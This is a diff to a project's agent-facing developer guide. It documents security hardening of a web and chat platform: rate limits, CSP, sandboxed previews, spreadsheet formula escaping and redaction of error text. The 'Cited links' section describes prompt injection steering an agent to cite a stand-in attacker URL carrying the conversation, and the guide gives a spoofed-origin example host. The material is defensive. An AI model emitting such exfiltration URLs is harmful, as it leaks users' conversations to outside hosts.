@@ -127,6 +127,63 @@ Where each part of the permission system lives (read the one you touch):
 | Invitations and IdP group bindings | `apps/api/app/services/invites/AGENTS.md` |
 | Graph access (placements and shared graphs as IAM policies) | `apps/api/app/services/graph/AGENTS.md` |
 | The built-in identity provider and its trusted `/idp` route | `libs/naas-abi-idp/AGENTS.md` |
+| The WebSocket: rooms, who may broadcast what, checks of connected sockets | `apps/api/app/services/websocket/AGENTS.md` |
+
+### Usage limits: what one caller may spend (#904, C10, B5, An6, Gn8, Bn11, Bn12, Cn8)
+
+The platform's model, speech and search keys, its disk and its CPU are shared by everyone who signs in.
+`nexus_config.usage_limits` (`naas_abi/apps/nexus/usage_limits_config.py`, documented field by field)
+bounds one caller's share; the defaults sit well above what a person does by hand.
+
+Decision:
+
+- **One meter, in the database.** `apps/api/app/services/usage_limits.py` counts what a user, a workspace
+  or a client address spent in a sliding window, in `rate_limit_events` (`units`, migration 0076): 1 a
+  request for a rate, the request's size for a budget. A request is refused with 429 and `Retry-After`
+  once what was spent reaches a limit (the request that crosses a budget runs); a refused request spends
+  nothing. Every API process shares the count. Concurrent requests are serialized per holder and bucket
+  (PostgreSQL: a transaction-scoped advisory lock; SQLite: the write lock its first insert takes), so a burst
+  of parallel calls passes no limit: the rows are written first, the totals read after, and a refusal rolls
+  back. Old events are purged by the hourly housekeeping (`services/housekeeping`,
+  `rate_limit.event_retention()`, at least a day), which keeps every window here whole.
+- **Model turns**: the chat (`/api/chat/complete`, `/api/chat/stream`, once the turn is authorized) and the
+  OpenAI gateway (`/api/v1/chat/completions`) count against the same per-user and per-workspace rates and
+  daily character budgets. Nexus meters no provider's tokens: the budget is in characters a client asks a
+  model to read (the chat: message, history, system prompt and client context, and
+  `model_chars_per_image` for each image of the message or the history; the gateway: the latest user
+  message, the only one its agent is sent).
+- **Speech and transcription** (`/api/speech`, `/api/transcribe`, on the platform's key): a rate and a
+  daily budget per user (characters spoken, audio bytes); audio is read within `transcribe_max_bytes`
+  (413). Speech counts the request before it prepares any text, and prepares at most
+  `MAX_PREPARED_CHARS` of it (four times what is spoken). A caller may name only a speech model of the platform's defaults, of its secrets
+  (`OPENROUTER_TTS_MODEL`, ...) or of `usage_limits.speech_models`: any other is 400.
+- **Web search** (`/api/search/web`, `/api/search/suggestions`): a rate per user each.
+- **Public sign-in routes** (`/api/auth/oidc/login`, `/api/auth/oidc/route`): one rate per client address
+  (as uvicorn resolves it, `X-Forwarded-For` from trusted proxies only). `/login` past it sends the browser
+  back to the login page with `sso_error=too_many_attempts`.
+- **Disk**: icon images live in the workspace's drive within `icon_images_per_workspace`
+  (`apps/api/app/services/ontology/AGENTS.md`); Workspace Files stay within `workspace_storage_bytes`, and
+  a folder archive within `archive_max_bytes` (`apps/api/app/services/files/AGENTS.md`).
+- **The web app's fetch routes** (`/api/image-data` remote images, `/api/link-preview`): a rate per user in
+  the web process's memory (`apps/web/src/lib/user-rate-limit.ts`; `NEXUS_WEB_IMAGE_FETCHES_PER_MINUTE`,
+  `NEXUS_WEB_LINK_PREVIEWS_PER_MINUTE`, 0 turns one off). The web host has no database of its own.
+- **CPU**: the source tools' search runs a model-chosen pattern on the `regex` engine with a time budget
+  and a length cap (`naas_abi/tools/nexus_source_tools.py`).
+
+Consequences:
+
+- `rate_limit_enabled: false` turns every limit off, and 0 turns off one. A deployment that serves scripts
+  (a coding environment's agent, a batch job with a personal key) raises the rates it needs.
+- Each check takes a lock per holder and bucket for the length of one small transaction: one caller's
+  parallel requests queue on it, other callers do not. The web limits are per web process.
+- This meter counts `rate_limit_events` itself (`SUM(units)`), not through `rate_limit.ensure_under_limit`,
+  so the housekeeping does not learn its windows: they stay at most a day (`RequestRate.window_seconds`), the
+  shortest retention it keeps. A longer window needs `event_retention()` raised with it.
+- A 429 from the chat or the gateway is an error the client shows; nothing is queued or retried.
+- Tests: `services/usage_limits_test.py`; route tests next to each route (`speech_test.py`,
+  `transcribe_test.py`, `chat__primary_adapter__FastAPI_test.py`,
+  `openai_gateway__primary_adapter__FastAPI_test.py`, `search__primary_adapter__limits_test.py`,
+  `oidc__primary_adapter__limits_test.py`); `app/conftest.py` gives every API test a meter of its own.
 
 ### Sign-in through identity providers
 
@@ -135,7 +192,7 @@ token, and no token signed with `secret_key`. People sign in at an OIDC identity
 trusts (`identity.providers`; the built-in one, `libs/naas-abi-idp`, is the default), and Nexus is its
 relying party. Read `apps/api/app/services/oidc/AGENTS.md` before touching it: sign-in (PKCE, the
 engine redeems the code), one Nexus `users` row per `(issuer, sub)` whose id is the IAM principal id,
-the `nexus_session` cookie and its CSRF token, what a cookie never authenticates (pages, frames), the
+the `__Host-nexus_session` cookie and its CSRF token, which provider an email is trusted from, what a cookie never authenticates (pages, frames), the
 link of the old login's accounts at their first sign-in (`abi user migrate`), and the key of workspace
 secrets (`secrets_encryption_key`, `NEXUS_SECRETS_KEY`).
 
@@ -144,6 +201,9 @@ secrets (`secrets_encryption_key`, `NEXUS_SECRETS_KEY`).
 - The web app holds the cookie session only and keeps no token (`stores/auth.ts`): use `authFetch`, or
   `withAuth` / `getAuthHeader(method)` + `authCredentials()` for a raw `fetch`, and `selectSession` /
   `hasSession` to know whether someone is signed in.
+  `authFetch` sends the session (`credentials: 'include'`) and the CSRF token to the API's origin alone
+  (`lib/api-origin.ts`, parsed origins): any other URL gets a plain request with `credentials: 'omit'`,
+  whose 401 never re-reads or ends the session (#904, Gn2; `stores/auth.test.ts`).
 - A route that serves user bytes sends `user_content_headers` (`core/user_content.py`): user content
   never runs on the API origin, which holds the cookie.
 
@@ -158,6 +218,20 @@ hours, revocable) that open their own routes and are never sessions. The table, 
 delegations Nexus makes over NATS for the signed-in user are in
 `apps/api/app/services/oidc/AGENTS.md` ("Credentials: which kind goes where"). Personal API keys:
 `services/api_keys/` (`/api/iam/api-keys`, session-only; the page is `app/account/api-keys`).
+
+### What a client is told, what the log keeps, what is purged (#904)
+
+- **Errors.** An answer carries a fixed message, never an exception's text, a traceback or an upstream body: those name hosts, paths and keys, and stay in the server log. The ontology routes (`OntologyServiceUnavailableError` and the overview graph, A5), speech and transcription (`api/endpoints/speech.py`, `transcribe.py`: a provider's refusal is a 502 naming its status, never the provider's own status, whose 401 the web app would read as the end of its session), chat ingestion jobs and agent tool errors (Cn7: `naas_abi_core` `tool_error_message` keeps the text of a `ToolException` and of an IAM refusal, tells a pydantic `ValidationError` by field and reason without the values, and names any other exception by its type, `ValueError` and its library subclasses included: a tool raises `ToolException` for what the model must read). `provider_runtime.client_error_message` does the same for chat providers.
+- **Logs.** Socket.IO and Engine.IO log no packets (`services/websocket/AGENTS.md`, C9).
+- **Housekeeping** (`services/housekeeping.py`, started by the API, hourly in each process, each step on its own, An3): `rate_limit_events` older than `rate_limit.event_retention()`, computed at each pass as the longest of a day, `rate_limit_window_seconds` (an operator may set it above a day), the module's explicit windows and the longest window asked for in the process, so no window loses an event it still counts; and `auth_sessions` that ended more than 30 days ago except each user's most recent one (view as reads its groups).
+- **Anonymous routes** are listed with their reason in `apps/api/app/main_public_routes_test.py`: routes, mounts (`/avatars`, `/organizations`, `/uploads`, `/ws`) and the modules' `unguarded_api_paths` and `api_checks_its_callers`, read from their source (An5). A new one fails the test until it is listed.
+- **Avatars.** `/api/auth/avatar/user/{id}[/org[/{org}]]` answers only with the `?v=` of the stored URL (the start of the picture's SHA-256), so pictures cannot be listed by user id; the legacy `/api/auth/avatar/{filename}` reads and never writes, its files are moved at start (`move_legacy_avatars`, file by file: one that fails is left for the next start, An4).
+
+### Transport security of the API: HSTS and CORS origins (#914, A2)
+
+Decision (`apps/api/app/core/transport_security.py`): the API is *deployed* when `environment` is `production` (the `abi deploy local` and `abi deploy dokploy` templates set `ENVIRONMENT=production`) or its `frontend_url` is https on a host that is not this machine. A deployed API sends HSTS (never to a loopback frontend such as a local stack's `nexus.localhost`, whose certificate the browser may not trust) and trusts `https://` origins only, for credentialed CORS, Socket.IO and the `frame-ancestors` of embeddable paths. The any-`localhost` origin rule is `abi dev up`'s only: `environment: development` and a plain-HTTP frontend, whatever `nexus_env` says. `environment` is read one way everywhere (`is_production`, `is_development`: case and spaces ignored). The engine's landing page (`/`) keeps the policy it sends (its inline style by hash), and the docs pages get no default policy (on in production only through `api.docs_enabled`).
+
+Consequences: a configured `http://` origin is dropped with a warning on a deployed API; a deployed stack is used through its TLS web host. Tests: `core/transport_security_test.py`, `core/frame_ancestors_test.py`.
 
 ### Business workspace vs Code workspace
 
@@ -196,7 +270,23 @@ seconds at most), so their first requests to these routes carry it. A URL a page
 loopback, private, link-local or Docker network address), the connection made to the address that was
 checked, three redirects, a size and a time cap. `/api/image-data` serves remote answers only as raster
 images, and every image with `nosniff` and a sandboxing CSP. A logo the API serves is read from the API
-with the session (`lib/logo-data-uri.ts`), never through these routes.
+with the session (`lib/logo-data-uri.ts`), never through these routes. Remote images and link previews are
+limited per user (`lib/user-rate-limit.ts`, "Usage limits" above).
+
+### Security headers and active content (the web origin)
+
+The web origin holds the signed-in person's pages; nothing shown there may run script as Nexus (#904, G4, G3, G8).
+
+- **Headers.** Every page answers with a Content-Security-Policy carrying a new nonce per request, and over https to a public host with HSTS (`middleware.ts`, `lib/security-headers.ts`). The middleware passes the nonce to the page as `x-nonce` (the root layout puts it on its inline scripts and next-themes'; they are plain `<script>` elements, parsed before any module runs, because `next/script` would hydrate a nonce the browser has hidden as a mismatch) and the policy on the request, where Next reads it to put the nonce on its own scripts; reading `headers()` makes every page render per request. Every response also gets `nosniff`, `Referrer-Policy: strict-origin-when-cross-origin` and `X-Frame-Options: SAMEORIGIN` (`next.config.js`, with `poweredByHeader: false`). `/api/*`, `/app-html/*` and the preview frame keep their own headers.
+- **The policy.** `script-src 'self' 'nonce-…' 'wasm-unsafe-eval'` and the pinned Monaco build (`'unsafe-eval'` in development only); `connect-src` this origin, the API and its WebSocket, the public map feeds read from the browser, the PDF engine's host, the configured Ollama and `NEXUS_CSP_CONNECT_SRC`; `style-src 'self' 'unsafe-inline' https:` and `font-src 'self' data: https:` (a style runs no script, and the `srcdoc` frames that remain, cover thumbnails and email bodies with `sandbox=""`, render CDN stylesheets and icon fonts); `img-src` and `frame-src` any `https` source plus the API; `object-src 'none'`, `base-uri 'self'`, `form-action 'self'`, `frame-ancestors 'none'`; `upgrade-insecure-requests` on an https page whose API is https too (never with the local http API behind Caddy, which has no https to upgrade to).
+- **Decision: the policy and the browser resolve the API with one function.** `lib/api-url.ts` `resolveApiUrl` is what `getApiUrl()` runs in the browser (runtime config, then the built-in `NEXT_PUBLIC_API_URL`, then `api.<host>` on a public host or `api.localhost` beside `*.localhost`, with the https page's `:9879` loopback replaced by `api.localhost`), and what the middleware runs for `connect-src`, given the page's protocol and host (`X-Forwarded-Proto`/`X-Forwarded-Host` behind a proxy) and the runtime config the layout writes (`lib/server-runtime-config.ts`). Consequences: a change of the client's rule changes the policy with it; `lib/security-headers.test.ts` pins both against each other for each deployment shape.
+- **Decision: script is locked down, images and frames are not.** Images come from identity providers, logos, user-added basemaps and search results, frames from module apps, coding environments and app catalogs, at hosts each deployment chooses: an allow-list of hosts would break them, and neither an image nor a cross-origin frame runs script here. Consequences: a page loading a remote image is not stopped by the CSP (the chat reaches no URL by itself: "Cited links"); a new browser-side `fetch` to another host must be added to `connect-src` (or `NEXUS_CSP_CONNECT_SRC`), or it fails; a cited PDF on another host opens in a new tab instead of the panel.
+- **Decision: previews of untrusted documents run in the preview frame, not in a `srcdoc`.** A `srcdoc` frame inherits the page's policy: its scripts would need the page's nonce (which the document could read and send out) and its CDN styles and loader-inserted scripts would be refused. The slide, document and sheet previews and the file browser's HTML preview use `DocumentFrame` (`components/document-frame.tsx`): it loads `/preview-frame` (`app/preview-frame/route.ts`, `lib/preview-frame.ts`), a page whose own policy sandboxes it to an opaque origin (no `allow-same-origin`, whatever frames or opens it), allows any script, style, font and image, and lets only Nexus frame it; its loader takes the document from its parent by postMessage, once, and writes it. Consequences: a preview never sees the page nonce and renders as it did before the page policy; a new document loads a new frame (as a new `srcdoc` did); a frame that keeps `srcDoc` must run nothing (`sandbox=""`), which `lib/preview-frame.test.ts` checks over every component.
+- **User files are never active content of this origin.** An image the API serves behind the session is shown from an object URL only when it is a raster type; an SVG (or anything else) is a `data:` URI, which has no origin of ours (`lib/image-object-url.ts`: the file browser, Maps basemap and logo previews, the desk wallpaper, the system data viewer); a PDF preview is always typed `application/pdf`. `/api/image-data` reads repository images from asset folders only (`assets/`, `public/`, never under `storage/`, compared case-insensitively for a case-insensitive file system: `lib/local-image-file.ts`, G7).
+- **Branding values.** An organization's and a workspace's colours, lengths, font family, font stylesheet and image URLs are checked when stored (`api/app/core/branding_values.py`) and when read (`lib/branding-values.ts`, `safeBranding` in the organization and workspace stores and the tenant context): a font stylesheet is `https` Google Fonts or Typekit only, an image `http(s)`, a site path or a module asset path with nothing that ends a CSS `url()` (G8).
+- **Exports.** A CSV field a spreadsheet would read as a formula (`= + - @`, tab, CR) is prefixed with `'` (`lib/csv-field.ts`); the sheets XLSX export writes a formula that reaches outside the workbook as text (`sheets/xlsx_export.py`, G6): a call of `WEBSERVICE`, `HYPERLINK`, `IMPORT*` and the like, a DDE link (`|`), or an external reference, which Excel resolves on open (a `[` outside a string, so a structured table reference `Table1[Col]` becomes text too, or a quoted sheet name holding a path or URL). Strings and quoted sheet names are read in one left-to-right pass, and a sheet name holding a `"` or an unbalanced quote makes the formula text: a `"` in a sheet name must not open a string that hides the code after it.
+- **The browser keeps no conversation.** The persisted workspace state keeps conversations without their messages (opening one reads them from the API), and a sign-out or an ended session removes every key of `localStorage` and `sessionStorage` but the device's theme (`DEVICE_PREFERENCE_KEYS`): the web origin is Nexus's alone and its keys come in many shapes (`nexus-`, `nexus:`, `nexus.`, `graph-imports-<ws>`, column widths), so nothing is matched by prefix and a new key is covered by default (`lib/nexus-storage.ts`, Gn5). Crash screens show a stack in development only (`lib/error-report.ts`, Gn6).
+- Tests: `lib/security-headers.test.ts` (policy, middleware, `next.config.js` headers, the API the browser calls), `lib/preview-frame.test.ts` and `components/document-frame.test.ts`, `lib/image-object-url.test.ts`, `lib/local-image-file.test.ts`, `lib/branding-values.test.ts` and `api/app/core/branding_values_test.py`, `lib/csv-field.test.ts` and `sheets/xlsx_export_test.py`, `stores/auth-logout-storage.test.ts`, `lib/error-report.test.ts`, `app/api/routes.test.ts` (the web app's server routes: no API proxy, G9).
 
 ### View as (the web side)
 
@@ -499,7 +589,7 @@ The Maps sidebar mirrors Search sources: collapsible **Public / Private / Custom
    "icon": "MapPin", "order": 0, "endpoint": "/api/acme/sites" }]
 ```
 
-Every environment-registered layer renders through `MapsCustomFeed` and fetches through the authed proxy at `/api/maps/custom/[datasetId]`, which requires a Bearer token plus `workspace_id` and is never cached. `endpoint` must be a **path on the Nexus API**: the proxy forwards the caller's token, so absolute and protocol-relative URLs are rejected at parse time, as are ids that are not route-safe and ids that shadow a built-in dataset.
+Every environment-registered layer renders through `MapsCustomFeed`; an API feed (`feed_type: geojson_url`) is read by the member's browser from its `feed_url` on the Nexus API with their own session (`mapsApiFeedUrl`, plus `workspace_id`, never cached). `endpoint` must be a **path on the Nexus API**, checked as written and percent-decoded (`is_nexus_api_path`, `isNexusApiPath`: `%2e%2e` is `..`), so absolute and protocol-relative URLs are rejected at parse time, as are ids that are not route-safe and ids that shadow a built-in dataset. The web proxy `/api/maps/custom/*` is gone (#904, Bn6): it required a Bearer token no browser session sends.
 
 **Runtime graph layers.** Modules may instead call `register_map_layer(app, GraphMapLayer(...))` from their FastAPI hook. `GET /api/maps/layers?workspace_id=...` discovers only layers whose declared graph is readable. `/api/maps/layers/{id}` checks authentication, workspace membership and graph grants, then supplies a scoped store to the module projection. The browser loads these Custom layers through `MapsGraphFeed` without deployment-specific frontend configuration. Optional pin metadata (`entityUri`, `graphUri`, `country`, `precision`, `observedAt`, `sources`, `relationships`, `address`, `photoUrl`, `streetViewUrl`, `imageSearchUrl`) enables search, country filtering, the KG inspector, cited photos and constructed Street View / image-search links. The pin inspector is a place card: photo strip, title, action chips, then address. Cited `foaf:depiction` HTTPS URLs are included when present. `/api/maps/place` returns Google Place Photos and Details when `GOOGLE_PLACES_API_KEY` or `GOOGLE_MAPS_API_KEY` is set on nexus-web. Without a key, the first photo is Street View Static via `/api/maps/streetview` (OSM preview if that API is also keyless). Do not scrape Google Images or ship keys as `NEXT_PUBLIC_*` or `VITE_*`. Street View and Directions use lat/lng via the Google Maps URLs API; do not hardcode Place FIDs. Never substitute a local ledger when the live graph is empty. See `services/maps/AGENTS.md`.
 
@@ -746,7 +836,13 @@ Route parsing lives in `lib/chat-route.ts` and is imported by `workspace-layout.
 
 ### Cited links
 
-An answer's sources are every `http(s)` URL of its text, its tool outputs and its sources, so text an agent read chooses them. `components/chat/citation-frames.ts` decides how they are framed: a page of this app or of the API is never framed (it opens in a new tab), the hidden embeddability probe is `sandbox=""` (no script, an origin of its own), and the preview panel's sandbox never holds `allow-same-origin`. Tests: `citation-frames.test.ts`.
+An answer's sources are every `http(s)` URL of its text, its tool outputs and its sources, so the model or text an agent read chooses them (`components/chat/chat-links.ts`).
+
+- **Decision: rendering an answer reaches none of its URLs.** Live or from history, the chat sends no request to a URL of an answer: no existence or embeddability probe, no hidden frame, no remote `<img>`. A URL is reached only on a click: a cited page opens in a new tab (`noopener,noreferrer`), a cited PDF in the PDF panel. An image of an answer (`![alt](src)`) is a placeholder naming its host (`chat-markdown-image.tsx`); its Load button fetches it from the API when it is one of the API's, any other `https` image through `/api/image-data` (public internet only, raster only), and a plain `http` image never. Only a `data:image/(png|jpeg|gif|webp|avif)` image of the answer itself shows at once (react-markdown drops `data:` URLs: `chatUrlTransform` keeps those as an image `src`, nothing else). What was loaded is the `src` clicked: another `src` at that place is a placeholder again. A linked image (`[![alt](img)](url)`) is not put inside its link (the link follows it, named by its host), and a click on the placeholder never reaches a link around it, so Load reaches the image alone. Why: a page the agent read could make it cite `https://attacker/?d=<the conversation>` or an intranet URL, and every probe or image load was a zero-click exfiltration or blind GET (#904, G1).
+- **Decision: the chat frames no page an answer cites.** The preview panel that framed any site (sandboxed, but inside the Nexus chrome) is gone; the sources list shows each URL's host first and its full URL on hover (#904, Gn3). Consequences: the sources list no longer marks a URL reachable or not, and no page opens beside the chat. A title or favicon preview, if one comes back, is read through `/api/link-preview` (the web host's guarded fetcher) on a hover or click, never from the browser.
+- **Decision: "the API" is a parsed origin, never a prefix.** `lib/api-origin.ts` (`isApiUrl`) compares scheme, host and port: `https://api.host.attacker.example` starts with `https://api.host` and is another site. The PDF panel reads a PDF with the session only when it is on the API's origin, any other with no credentials and no referrer (#904, Gn1).
+
+Tests: `chat-requests.test.ts` (an answer with a bare URL, a markdown link, a markdown image, a tool output and sources renders with no `fetch`, frame, image or `window.open`, live and from history; each is reached only on its click; a linked image loads alone; a replaced image is a placeholder again; a raster `data:` image shows at once; the PDF panel's credentials), `chat-links.test.ts`, `lib/api-origin.test.ts`.
 
 ### Semantic CSS
 
@@ -887,7 +983,7 @@ src/components/access/
 - **Sub-policies.** A new policy may be a sub-policy of one listed at the scope ("Sub-policy of"; managed policies are roles to start from, not parents). The builder then reads `/publishers?parent=&derive=true`: what the caller holds there within the parent's chain (IAM's `grantable(parent=, derive=True)`), so it offers only what the parent has and the caller may grant, and a parent that creating the policy would refuse (not derivable, not the owner's, too deep, not found: 403/404/422) is refused there: its words show under the picker and Create is disabled. Any other failure (IAM unavailable, a chain it cannot read) is shown with Retry and blocks nothing: IAM judges the save. While a new parent is read the builder says it is loading. Choices left unfinished (actions without resources, or the reverse) stay across the reload as far as the type is still offered. An existing sub-policy is edited within its parent (`derive` off: reading the parent is enough).
 - **The Statements view** suggests only what the caller may grant: the actions and types of the same `/publishers` answer (`grantableCatalogs`), the patterns they may grant the statement's actions on first (`grantablePatterns`), and the ids of the step being typed from `GET /resources` (`typedStep`; a module's items once `<module>/` is typed), each only where the listing names it (what was typed before the id is the listed resource's container, at `${scope}/` or written whole) and only when the caller may grant it (`grantableOn`, as the builder). Never every catalog, and not `/api/modules/scopes`. The simulator (platform only) still suggests from `/catalogs`.
 - **No role brings a feature.** There are no role feature defaults to edit: a feature comes from a policy (a workspace's "Features of <role>", made once from the old defaults), attached from a policy's or a person's page. An invitation carries no policy: the people forms pick capability groups (`CapabilityGroupPicker`, `components/invitations/invite-policy-picker.tsx`, from `GET …/capability-groups`).
-- **The people pages (#1589).** A person is a level (Member or Viewer, in all their workspaces, `LEVEL_EVERYWHERE_NOTE`), the workspaces they work in each with "admin", org admin or not, and capability groups; no role and no Owner is picked. Organization › Users › person edits all of it (`[userId]/member-access-editor.tsx`, saved as `PATCH …/members/{id}` with `org_admin`, `level`, `capabilities` and `PUT …/members/{id}/workspaces`); its "Remove from organization" (`DELETE …/members/{id}/access`) leaves every group of the organization and shows the API's 409 for the last org admin. Workspace › Users › Add and Create user pick the level, admin and capability groups. Platform › Users: Create user has "Platform admin"; a person's page opens on "Platform access (automatic)" (`platform-access.tsx`, `GET /api/admin/users/{IAM id}/access`, one request: the API finds the account, #1608), read-only.
+- **The people pages (#1589).** A person is a level (Member or Viewer, chosen in each organization and applying in all their workspaces of it, #905, `LEVEL_EVERYWHERE_NOTE`), the workspaces they work in each with "admin", org admin or not, and capability groups; no role and no Owner is picked. Organization › Users › person edits all of it (`[userId]/member-access-editor.tsx`, saved as `PATCH …/members/{id}` with `org_admin`, `level`, `capabilities` and `PUT …/members/{id}/workspaces`); its "Remove from organization" (`DELETE …/members/{id}/access`) leaves every group of the organization and shows the API's 409 for the last org admin. Workspace › Users › Add and Create user pick the level, admin and capability groups. Platform › Users: Create user has "Platform admin"; a person's page opens on "Platform access (automatic)" (`platform-access.tsx`, `GET /api/admin/users/{IAM id}/access`, one request: the API finds the account, #1608), read-only, with their level in each organization (`levelsByOrganization`). An invite of someone who has an account and is not of the organization answers `status: pending` (`CreatedPerson.pending`: "asked to join", never "added"); the invitee answers it in the `ReceivedInvitations` banner of the root layout (`components/invitations`, `lib/received-invitations.ts`, `/api/invitations/received`, #905).
 - The client is `src/lib/iam-admin/` (`types.ts` is the contract, `api.ts` one function per route, `use-access.ts`). Gate a button with `can('iam:...')`, never a role name or a level; a row at another level than the page's, with `access` at that level (`policy-owners.useActionsAt`, asked once per level), and name containers with `useContainerNames`.
 - Tests: jsdom render tests beside each view (`@/lib/testing/mount`), pure model tests (`builder-model.test.ts`: publisher order, types and actions, resources picked or a wildcard, statements written and read back, sub-policy narrowing), and `access-page.test.ts`, which renders every page at the three scopes for a platform admin (everything), an organization admin (organization and workspace Policies and Groups), a workspace admin (their workspace only), a delegated lister holding only `iam:ListPolicies` (exactly that), a policy builder holding only `iam:CreatePolicy` (Policies, no list), a holder of `iam:ListAttachments` (Policies) and a viewer and a stranger (nothing), and checks the menus agree. `policies.test.ts` checks that a user holding only agent A and `iam:CreatePolicy` is offered A alone, in the builder and in the Statements view. `people/person.test.ts` renders a person's page for each viewer as the API answers them (the platform admin: every level and the group; an organization's admin: inside the organization; a workspace's admin: what IAM lets them list; a member: nothing), and the role of an account linked from the old login (changed as its members name it, never one's own); `access-page.test.ts` opens that account on its page and from a group's members, and links a group only where Groups is shown; `access-paths.test.ts` the addresses and the old Roles & permissions redirects; `components/settings/settings-access.test.ts` which persona sees which page of Access at each level; `groups.test.ts` a group's page (opened by link even when the list fails), `policy-attachments.test.ts` where a policy is attached (an unattached one, Refresh asking again).
 
